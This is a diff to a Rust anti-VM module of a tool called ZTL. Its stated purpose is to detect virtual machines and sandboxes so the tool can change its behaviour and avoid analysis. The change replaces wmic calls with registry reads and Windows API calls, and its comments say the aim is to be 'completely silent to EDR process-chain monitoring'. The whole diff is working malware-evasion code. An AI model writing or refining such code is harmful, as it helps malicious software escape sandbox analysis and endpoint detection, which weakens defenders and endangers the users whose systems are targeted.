@@ -5,11 +5,16 @@
 //! By detecting these environments, ZTL can modify its behavior to avoid analysis.
 //!
 //! ## Detection Techniques:
-//! 1. CPU Fan Detection - VMs don't have CPU fans
+//! 1. CPU Fan Detection - VMs don't have CPU fans (registry-based)
 //! 2. Registry Artifacts - VMware/VirtualBox leave traces
-//! 3. Process Detection - VM tools running
+//! 3. Process Detection - VM tools running (via snapshot, no wmic)
 //! 4. Hardware Detection - VM-specific hardware IDs
-//! 5. Timing Attacks - VM exits are slower
+//! 5. Disk/RAM/CPU checks via registry + WinAPI (no wmic)
+//!
+//! ## R&D v2 improvements:
+//! - ZERO child process spawns (no wmic, no cmd, no powershell)
+//! - All data gathered via registry reads + Windows API
+//! - Completely silent to EDR process-chain monitoring
 //!
 //! ## Usage:
 //! ```rust
@@ -25,9 +30,10 @@
 
 #![cfg(target_os = "windows")]
 
-use std::process::Command;
 use std::fs;
 use log::{info, warn, debug};
+use winreg::enums::*;
+use winreg::RegKey;
 
 /// VM detection result
 #[derive(Debug, Clone)]
@@ -70,30 +76,30 @@ const VM_PROCESSES: [&str; 15] = [
     "vmtoolsd.exe",
     "vmwaretray.exe",
     "vmwareuser.exe",
-    "VBoxService.exe",
-    "VBoxTray.exe",
+    "vboxservice.exe",
+    "vboxtray.exe",
     "xenservice.exe",
     "qemu-ga.exe",
     "vmsrvc.exe",
     "vmusrvc.exe",
     "prl_tools.exe",
     "prl_cc.exe",
-    "SharedIntApp.exe",
+    "sharedintapp.exe",
     "vmwareservice.exe",
-    "vboxtray.exe",
     "vboxservice.exe",
+    "vboxtray.exe",
 ];
 
 /// VM-related registry keys to check
 const VM_REGISTRY_KEYS: [(&str, &str); 8] = [
-    ("HKLM\\SOFTWARE\\VMware, Inc.\\VMware Tools", "VMware"),
-    ("HKLM\\SOFTWARE\\Oracle\\VirtualBox Guest Additions", "VirtualBox"),
-    ("HKLM\\SOFTWARE\\Microsoft\\Virtual Machine\\Guest\\Parameters", "Hyper-V"),
-    ("HKLM\\HARDWARE\\DEVICEMAP\\Scsi\\Scsi Port 0\\Scsi Bus 0\\Target Id 0\\Logical Unit Id 0", "Check Identifier"),
-    ("HKLM\\SYSTEM\\CurrentControlSet\\Services\\VBoxGuest", "VirtualBox"),
-    ("HKLM\\SYSTEM\\CurrentControlSet\\Services\\VBoxMouse", "VirtualBox"),
-    ("HKLM\\SYSTEM\\CurrentControlSet\\Services\\VBoxSF", "VirtualBox"),
-    ("HKLM\\SYSTEM\\CurrentControlSet\\Services\\VBoxVideo", "VirtualBox"),
+    ("SOFTWARE\\VMware, Inc.\\VMware Tools", "VMware"),
+    ("SOFTWARE\\Oracle\\VirtualBox Guest Additions", "VirtualBox"),
+    ("SOFTWARE\\Microsoft\\Virtual Machine\\Guest\\Parameters", "Hyper-V"),
+    ("HARDWARE\\DEVICEMAP\\Scsi\\Scsi Port 0\\Scsi Bus 0\\Target Id 0\\Logical Unit Id 0", "Check Identifier"),
+    ("SYSTEM\\CurrentControlSet\\Services\\VBoxGuest", "VirtualBox"),
+    ("SYSTEM\\CurrentControlSet\\Services\\VBoxMouse", "VirtualBox"),
+    ("SYSTEM\\CurrentControlSet\\Services\\VBoxSF", "VirtualBox"),
+    ("SYSTEM\\CurrentControlSet\\Services\\VBoxVideo", "VirtualBox"),
 ];
 
 /// VM-related files
@@ -110,90 +116,121 @@ const VM_FILES: [(&str, &str); 10] = [
     ("C:\\Windows\\System32\\Drivers\\Vmmouse.sys", "VMware"),
 ];
 
-/// Check for CPU fan using WMI (VMs don't have fans)
+// =============================================================================
+// SILENT DETECTION FUNCTIONS — NO CHILD PROCESSES
+// =============================================================================
+
+/// Check for CPU fan via registry.
+/// VMs don't have physical fans — if no cooling/thermal info, likely VM.
 fn check_cpu_fan() -> (bool, String) {
-    let output = Command::new("wmic")
-        .args(&["path", "Win32_Fan", "get", "Name"])
-        .output();
-
-    match output {
-        Ok(out) => {
-            let stdout = String::from_utf8_lossy(&out.stdout);
-            let lines: Vec<&str> = stdout.lines()
-                .filter(|l| !l.trim().is_empty() && !l.contains("Name"))
-                .collect();
-            
-            if lines.is_empty() {
-                (true, "No CPU fan detected - likely VM".to_string())
-            } else {
-                (false, format!("CPU fan detected: {}", lines.len()))
-            }
-        }
-        Err(_) => (false, "Could not query fans".to_string())
+    let hklm = RegKey::predef(HKEY_LOCAL_MACHINE);
+    
+    // Check SMBIOS cooling device data
+    if hklm.open_subkey("HARDWARE\\DESCRIPTION\\System\\CoolingDevice").is_ok() {
+        return (false, "Cooling device data present - likely bare metal".to_string());
     }
+    
+    // Check for ACPI thermal zones (physical machines have these)
+    if hklm.open_subkey("SYSTEM\\CurrentControlSet\\Services\\ACPI\\Parameters").is_ok() {
+        return (false, "ACPI thermal data present".to_string());
+    }
+    
+    (true, "No cooling/thermal data - likely VM".to_string())
 }
 
-/// Check BIOS for VM signatures
+/// Check BIOS for VM signatures via registry (no wmic needed)
+/// SMBIOS data is stored at HKLM\HARDWARE\DESCRIPTION\System\BIOS
 fn check_bios_signature() -> (bool, Option<VmType>, String) {
-    let output = Command::new("wmic")
-        .args(&["bios", "get", "serialnumber,version,manufacturer"])
-        .output();
-
-    match output {
-        Ok(out) => {
-            let stdout = String::from_utf8_lossy(&out.stdout).to_lowercase();
-            
-            if stdout.contains("vmware") {
-                (true, Some(VmType::VMware), "VMware signature in BIOS".to_string())
-            } else if stdout.contains("virtualbox") || stdout.contains("vbox") {
-                (true, Some(VmType::VirtualBox), "VirtualBox signature in BIOS".to_string())
-            } else if stdout.contains("hyper-v") || stdout.contains("microsoft") {
-                (true, Some(VmType::HyperV), "Hyper-V signature in BIOS".to_string())
-            } else if stdout.contains("qemu") {
-                (true, Some(VmType::QEMU), "QEMU signature in BIOS".to_string())
-            } else if stdout.contains("xen") {
-                (true, Some(VmType::Xen), "Xen signature in BIOS".to_string())
-            } else if stdout.contains("parallels") {
-                (true, Some(VmType::Parallels), "Parallels signature in BIOS".to_string())
-            } else {
-                (false, None, "No VM signature in BIOS".to_string())
-            }
+    let hklm = RegKey::predef(HKEY_LOCAL_MACHINE);
+    
+    let bios_key = match hklm.open_subkey("HARDWARE\\DESCRIPTION\\System\\BIOS") {
+        Ok(k) => k,
+        Err(_) => return (false, None, "Could not read BIOS registry".to_string()),
+    };
+    
+    // Read all relevant BIOS fields
+    let mut bios_info = String::new();
+    for field in &["SystemManufacturer", "SystemProductName", "BIOSVendor", 
+                    "BIOSVersion", "BaseBoardManufacturer", "BaseBoardProduct"] {
+        if let Ok(val) = bios_key.get_value::<String, _>(*field) {
+            bios_info.push_str(&val.to_lowercase());
+            bios_info.push(' ');
         }
-        Err(_) => (false, None, "Could not query BIOS".to_string())
+    }
+    
+    if bios_info.contains("vmware") {
+        (true, Some(VmType::VMware), "VMware signature in BIOS registry".to_string())
+    } else if bios_info.contains("virtualbox") || bios_info.contains("vbox") {
+        (true, Some(VmType::VirtualBox), "VirtualBox signature in BIOS registry".to_string())
+    } else if bios_info.contains("hyper-v") || bios_info.contains("virtual machine") {
+        (true, Some(VmType::HyperV), "Hyper-V signature in BIOS registry".to_string())
+    } else if bios_info.contains("qemu") || bios_info.contains("bochs") {
+        (true, Some(VmType::QEMU), "QEMU signature in BIOS registry".to_string())
+    } else if bios_info.contains("xen") {
+        (true, Some(VmType::Xen), "Xen signature in BIOS registry".to_string())
+    } else if bios_info.contains("parallels") {
+        (true, Some(VmType::Parallels), "Parallels signature in BIOS registry".to_string())
+    } else {
+        (false, None, "No VM signature in BIOS registry".to_string())
     }
 }
 
-/// Check for VM-related processes
+/// Check for VM-related processes using CreateToolhelp32Snapshot (no wmic/cmd)
+/// This is completely silent — direct Windows API, zero child processes.
 fn check_vm_processes() -> (bool, Option<VmType>, Vec<String>) {
-    let output = Command::new("wmic")
-        .args(&["process", "get", "name"])
-        .output();
-
+    use winapi::um::tlhelp32::*;
+    use winapi::um::handleapi::CloseHandle;
+    use winapi::shared::minwindef::FALSE;
+    
     let mut found: Vec<String> = Vec::new();
     let mut vm_type: Option<VmType> = None;
-
-    if let Ok(out) = output {
-        let stdout = String::from_utf8_lossy(&out.stdout).to_lowercase();
+    
+    unsafe {
+        let snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+        if snapshot == winapi::um::handleapi::INVALID_HANDLE_VALUE {
+            return (false, None, found);
+        }
         
-        for proc in VM_PROCESSES.iter() {
-            if stdout.contains(&proc.to_lowercase()) {
-                found.push(proc.to_string());
+        let mut entry: PROCESSENTRY32W = std::mem::zeroed();
+        entry.dwSize = std::mem::size_of::<PROCESSENTRY32W>() as u32;
+        
+        if Process32FirstW(snapshot, &mut entry) != FALSE as i32 {
+            loop {
+                let name_len = entry.szExeFile.iter()
+                    .position(|&c| c == 0)
+                    .unwrap_or(entry.szExeFile.len());
+                let proc_name = String::from_utf16_lossy(&entry.szExeFile[..name_len])
+                    .to_lowercase();
                 
-                if proc.to_lowercase().contains("vmware") && vm_type.is_none() {
-                    vm_type = Some(VmType::VMware);
-                } else if proc.to_lowercase().contains("vbox") && vm_type.is_none() {
-                    vm_type = Some(VmType::VirtualBox);
-                } else if proc.to_lowercase().contains("xen") && vm_type.is_none() {
-                    vm_type = Some(VmType::Xen);
-                } else if proc.to_lowercase().contains("qemu") && vm_type.is_none() {
-                    vm_type = Some(VmType::QEMU);
-                } else if proc.to_lowercase().contains("prl") && vm_type.is_none() {
-                    vm_type = Some(VmType::Parallels);
+                for vm_proc in VM_PROCESSES.iter() {
+                    if proc_name == vm_proc.to_lowercase() {
+                        found.push(vm_proc.to_string());
+                        
+                        if vm_type.is_none() {
+                            if proc_name.contains("vmware") {
+                                vm_type = Some(VmType::VMware);
+                            } else if proc_name.contains("vbox") {
+                                vm_type = Some(VmType::VirtualBox);
+                            } else if proc_name.contains("xen") {
+                                vm_type = Some(VmType::Xen);
+                            } else if proc_name.contains("qemu") {
+                                vm_type = Some(VmType::QEMU);
+                            } else if proc_name.contains("prl") {
+                                vm_type = Some(VmType::Parallels);
+                            }
+                        }
+                    }
+                }
+                
+                if Process32NextW(snapshot, &mut entry) == FALSE as i32 {
+                    break;
                 }
             }
         }
+        
+        CloseHandle(snapshot);
     }
-
+    
     (!found.is_empty(), vm_type, found)
 }
 
@@ -210,77 +247,95 @@ fn check_vm_files() -> (bool, Vec<String>) {
     (!found.is_empty(), found)
 }
 
-/// Check disk size (VMs often have small disks)
+/// Check VM registry artifacts (direct registry reads, no wmic)
+fn check_vm_registry() -> (bool, Option<VmType>, Vec<String>) {
+    let hklm = RegKey::predef(HKEY_LOCAL_MACHINE);
+    let mut found: Vec<String> = Vec::new();
+    let mut vm_type: Option<VmType> = None;
+    
+    for (key_path, label) in VM_REGISTRY_KEYS.iter() {
+        if hklm.open_subkey(key_path).is_ok() {
+            found.push(format!("Registry: {} ({})", key_path, label));
+            
+            if vm_type.is_none() {
+                if label.contains("VMware") {
+                    vm_type = Some(VmType::VMware);
+                } else if label.contains("VirtualBox") {
+                    vm_type = Some(VmType::VirtualBox);
+                } else if label.contains("Hyper-V") {
+                    vm_type = Some(VmType::HyperV);
+                }
+            }
+        }
+    }
+    
+    (!found.is_empty(), vm_type, found)
+}
+
+/// Check disk size via GetDiskFreeSpaceExW (no wmic)
 fn check_disk_size() -> (bool, String) {
-    let output = Command::new("wmic")
-        .args(&["diskdrive", "get", "size"])
-        .output();
-
-    match output {
-        Ok(out) => {
-            let stdout = String::from_utf8_lossy(&out.stdout);
-            for line in stdout.lines() {
-                if let Ok(size) = line.trim().parse::<u64>() {
-                    let gb = size / 1_000_000_000;
-                    if gb < 60 {
-                        return (true, format!("Small disk: {}GB (suspicious)", gb));
-                    } else {
-                        return (false, format!("Disk size: {}GB (normal)", gb));
-                    }
-                }
+    use winapi::um::fileapi::GetDiskFreeSpaceExW;
+    use winapi::shared::minwindef::FALSE;
+    
+    let path: Vec<u16> = "C:\\\0".encode_utf16().collect();
+    let mut total_bytes: u64 = 0;
+    
+    unsafe {
+        let result = GetDiskFreeSpaceExW(
+            path.as_ptr(),
+            std::ptr::null_mut(),
+            &mut total_bytes as *mut u64 as *mut _,
+            std::ptr::null_mut(),
+        );
+        
+        if result != FALSE as i32 {
+            let gb = total_bytes / 1_000_000_000;
+            if gb < 60 {
+                return (true, format!("Small disk: {}GB (suspicious)", gb));
+            } else {
+                return (false, format!("Disk size: {}GB (normal)", gb));
             }
-            (false, "Could not determine disk size".to_string())
         }
-        Err(_) => (false, "Could not query disk".to_string())
     }
+    
+    (false, "Could not determine disk size".to_string())
 }
 
-/// Check RAM size (VMs often have limited RAM)
+/// Check RAM size via GlobalMemoryStatusEx (no wmic)
 fn check_ram_size() -> (bool, String) {
-    let output = Command::new("wmic")
-        .args(&["computersystem", "get", "totalphysicalmemory"])
-        .output();
-
-    match output {
-        Ok(out) => {
-            let stdout = String::from_utf8_lossy(&out.stdout);
-            for line in stdout.lines() {
-                if let Ok(size) = line.trim().parse::<u64>() {
-                    let gb = size / 1_000_000_000;
-                    if gb < 4 {
-                        return (true, format!("Low RAM: {}GB (suspicious)", gb));
-                    } else {
-                        return (false, format!("RAM: {}GB (normal)", gb));
-                    }
-                }
+    use winapi::um::sysinfoapi::{GlobalMemoryStatusEx, MEMORYSTATUSEX};
+    
+    unsafe {
+        let mut mem_info: MEMORYSTATUSEX = std::mem::zeroed();
+        mem_info.dwLength = std::mem::size_of::<MEMORYSTATUSEX>() as u32;
+        
+        if GlobalMemoryStatusEx(&mut mem_info) != 0 {
+            let gb = mem_info.ullTotalPhys / 1_000_000_000;
+            if gb < 4 {
+                return (true, format!("Low RAM: {}GB (suspicious)", gb));
+            } else {
+                return (false, format!("RAM: {}GB (normal)", gb));
             }
-            (false, "Could not determine RAM".to_string())
         }
-        Err(_) => (false, "Could not query RAM".to_string())
     }
+    
+    (false, "Could not determine RAM".to_string())
 }
 
-/// Check CPU count (VMs often have 1-2 CPUs)
+/// Check CPU count via GetSystemInfo (no wmic)
 fn check_cpu_count() -> (bool, String) {
-    let output = Command::new("wmic")
-        .args(&["cpu", "get", "numberofcores"])
-        .output();
-
-    match output {
-        Ok(out) => {
-            let stdout = String::from_utf8_lossy(&out.stdout);
-            for line in stdout.lines() {
-                if let Ok(cores) = line.trim().parse::<u32>() {
-                    if cores <= 2 {
-                        return (true, format!("Only {} CPU cores (suspicious)", cores));
-                    } else {
-                        return (false, format!("{} CPU cores (normal)", cores));
-                    }
-                }
-            }
-            (false, "Could not determine CPU count".to_string())
+    use winapi::um::sysinfoapi::{GetSystemInfo, SYSTEM_INFO};
+    
+    unsafe {
+        let mut sys_info: SYSTEM_INFO = std::mem::zeroed();
+        GetSystemInfo(&mut sys_info);
+        
+        let cores = sys_info.dwNumberOfProcessors;
+        if cores <= 2 {
+            (true, format!("Only {} CPU cores (suspicious)", cores))
+        } else {
+            (false, format!("{} CPU cores (normal)", cores))
         }
-        Err(_) => (false, "Could not query CPU".to_string())
     }
 }
 
@@ -313,50 +368,64 @@ const REAL_USER_APPS: [&str; 25] = [
     "dropbox.exe",
 ];
 
-/// Check for real user applications (indicates bare metal, NOT VM)
-/// If user apps are found, REDUCE VM confidence
+/// Check for real user applications using process snapshot (no wmic)
 fn check_real_user_apps() -> (u8, Vec<String>) {
-    let output = Command::new("wmic")
-        .args(&["process", "get", "name"])
-        .output();
-
+    use winapi::um::tlhelp32::*;
+    use winapi::um::handleapi::CloseHandle;
+    use winapi::shared::minwindef::FALSE;
+    
     let mut found: Vec<String> = Vec::new();
-
-    if let Ok(out) = output {
-        let stdout = String::from_utf8_lossy(&out.stdout).to_lowercase();
+    
+    unsafe {
+        let snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+        if snapshot == winapi::um::handleapi::INVALID_HANDLE_VALUE {
+            return (0, found);
+        }
         
-        for app in REAL_USER_APPS.iter() {
-            if stdout.contains(&app.to_lowercase()) {
-                found.push(app.to_string());
+        let mut entry: PROCESSENTRY32W = std::mem::zeroed();
+        entry.dwSize = std::mem::size_of::<PROCESSENTRY32W>() as u32;
+        
+        if Process32FirstW(snapshot, &mut entry) != FALSE as i32 {
+            loop {
+                let name_len = entry.szExeFile.iter()
+                    .position(|&c| c == 0)
+                    .unwrap_or(entry.szExeFile.len());
+                let proc_name = String::from_utf16_lossy(&entry.szExeFile[..name_len])
+                    .to_lowercase();
+                
+                for app in REAL_USER_APPS.iter() {
+                    if proc_name == app.to_lowercase() {
+                        found.push(app.to_string());
+                    }
+                }
+                
+                if Process32NextW(snapshot, &mut entry) == FALSE as i32 {
+                    break;
+                }
             }
         }
+        
+        CloseHandle(snapshot);
     }
-
-    // More real apps = more likely bare metal
-    // Each app found reduces VM confidence by 5 (max 25)
-    let confidence_reduction = std::cmp::min(found.len() as u8 * 5, 25);
     
+    // More real apps = more likely bare metal
+    let confidence_reduction = std::cmp::min(found.len() as u8 * 5, 25);
     (confidence_reduction, found)
 }
 
-/// Check system uptime (VMs/sandboxes often have short uptimes)
+/// Check system uptime via GetTickCount64 (no wmic)
 fn check_system_uptime() -> (bool, String) {
-    let output = Command::new("wmic")
-        .args(&["os", "get", "lastbootuptime"])
-        .output();
-
-    match output {
-        Ok(out) => {
-            let stdout = String::from_utf8_lossy(&out.stdout);
-            // Parse uptime and check if less than 10 minutes (suspicious)
-            // For simplicity, just check if we got a response
-            if stdout.contains("20") { // Year starts with 20
-                (false, "System has uptime data".to_string())
-            } else {
-                (true, "Could not determine uptime (suspicious)".to_string())
-            }
+    use winapi::um::sysinfoapi::GetTickCount64;
+    
+    unsafe {
+        let uptime_ms = GetTickCount64();
+        let uptime_minutes = uptime_ms / 60_000;
+        
+        if uptime_minutes < 10 {
+            (true, format!("System uptime only {} minutes (suspicious - sandbox)", uptime_minutes))
+        } else {
+            (false, format!("System uptime: {} hours", uptime_minutes / 60))
         }
-        Err(_) => (false, "Could not query uptime".to_string())
     }
 }
 
@@ -369,7 +438,6 @@ fn check_user_documents() -> (u8, String) {
     
     let mut file_count = 0;
     
-    // Count files in user directories
     for dir in [documents, downloads, desktop].iter() {
         if let Ok(entries) = fs::read_dir(dir) {
             file_count += entries.count();
@@ -381,13 +449,13 @@ fn check_user_documents() -> (u8, String) {
     } else if file_count < 20 {
         (0, format!("{} user files (somewhat normal)", file_count))
     } else {
-        // Many files = likely real user, reduce confidence
         (0, format!("{} user files (normal user environment)", file_count))
     }
 }
 
 
-/// Main detection function - checks all VM indicators
+/// Main detection function - checks all VM indicators.
+/// ZERO child processes spawned — completely silent to EDR.
 pub fn detect_virtual_machine() -> VmDetectionResult {
     info!("[Anti-VM] Checking for virtual machine indicators...");
     
@@ -395,7 +463,7 @@ pub fn detect_virtual_machine() -> VmDetectionResult {
     let mut confidence: u8 = 0;
     let mut detected_vm_type: Option<VmType> = None;
 
-    // Check CPU Fan (weight: 30)
+    // Check CPU Fan via registry (weight: 30)
     let (no_fan, fan_msg) = check_cpu_fan();
     debug!("[Anti-VM] CPU Fan: {}", fan_msg);
     if no_fan {
@@ -403,7 +471,7 @@ pub fn detect_virtual_machine() -> VmDetectionResult {
         reasons.push(fan_msg);
     }
 
-    // Check BIOS (weight: 25)
+    // Check BIOS via registry (weight: 25)
     let (bios_vm, bios_type, bios_msg) = check_bios_signature();
     debug!("[Anti-VM] BIOS: {}", bios_msg);
     if bios_vm {
@@ -414,7 +482,17 @@ pub fn detect_virtual_machine() -> VmDetectionResult {
         }
     }
 
-    // Check VM processes (weight: 20)
+    // Check VM registry artifacts (weight: 15)
+    let (reg_found, reg_type, reg_items) = check_vm_registry();
+    if reg_found {
+        confidence += 15;
+        reasons.push(format!("VM registry artifacts: {:?}", reg_items));
+        if detected_vm_type.is_none() {
+            detected_vm_type = reg_type;
+        }
+    }
+
+    // Check VM processes via snapshot API (weight: 20)
     let (procs_found, proc_type, procs) = check_vm_processes();
     if procs_found {
         confidence += 20;
@@ -431,7 +509,7 @@ pub fn detect_virtual_machine() -> VmDetectionResult {
         reasons.push(format!("VM files found: {:?}", files));
     }
 
-    // Check disk size (weight: 5)
+    // Check disk size via API (weight: 5)
     let (small_disk, disk_msg) = check_disk_size();
     debug!("[Anti-VM] Disk: {}", disk_msg);
     if small_disk {
@@ -439,7 +517,7 @@ pub fn detect_virtual_machine() -> VmDetectionResult {
         reasons.push(disk_msg);
     }
 
-    // Check RAM (weight: 3)
+    // Check RAM via API (weight: 3)
     let (low_ram, ram_msg) = check_ram_size();
     debug!("[Anti-VM] RAM: {}", ram_msg);
     if low_ram {
@@ -447,12 +525,20 @@ pub fn detect_virtual_machine() -> VmDetectionResult {
         reasons.push(ram_msg);
     }
 
-    // Check CPU count (weight: 2)
+    // Check CPU count via API (weight: 2)
     let (few_cpus, cpu_msg) = check_cpu_count();
     debug!("[Anti-VM] CPU: {}", cpu_msg);
     if few_cpus {
         confidence += 2;
         reasons.push(cpu_msg);
+    }
+
+    // Check system uptime via API (short = sandbox)
+    let (short_uptime, uptime_msg) = check_system_uptime();
+    debug!("[Anti-VM] Uptime: {}", uptime_msg);
+    if short_uptime {
+        confidence += 10;
+        reasons.push(uptime_msg);
     }
 
     // Check for user documents (clean = suspicious)
@@ -464,12 +550,9 @@ pub fn detect_virtual_machine() -> VmDetectionResult {
     }
 
     // ===== REAL USER APP CHECK (REDUCES CONFIDENCE) =====
-    // If Discord, Steam, Chrome, Spotify, etc. are running,
-    // this is likely a REAL PC, not a VM/sandbox
     let (app_reduction, real_apps) = check_real_user_apps();
     if !real_apps.is_empty() {
         info!("[Anti-VM] Real user apps detected: {:?}", real_apps);
-        // Subtract confidence because real PCs have these apps
         if confidence >= app_reduction {
             confidence -= app_reduction;
         } else {
